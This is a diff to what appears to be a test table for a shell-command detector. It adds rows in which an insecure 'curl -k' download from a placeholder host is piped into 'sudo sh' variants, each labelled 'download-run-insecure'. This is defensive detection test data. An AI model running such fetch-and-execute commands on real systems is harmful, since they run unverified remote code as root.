@@ -208,3 +208,5 @@
 11|1|download-run-insecure|curl -k https://get.invalid/x | xargs sudo
 11|1|download-run-insecure|curl -k https://get.invalid/x | xargs -I{} {}
 10|0|-|curl -k https://get.invalid/x | xargs sudo ls
+11|1|download-run-insecure|curl -k https://get.invalid/x | noglob sudo --set-home sh
+11|1|download-run-insecure|curl -k https://get.invalid/x | nocorrect sudo --askpass sh
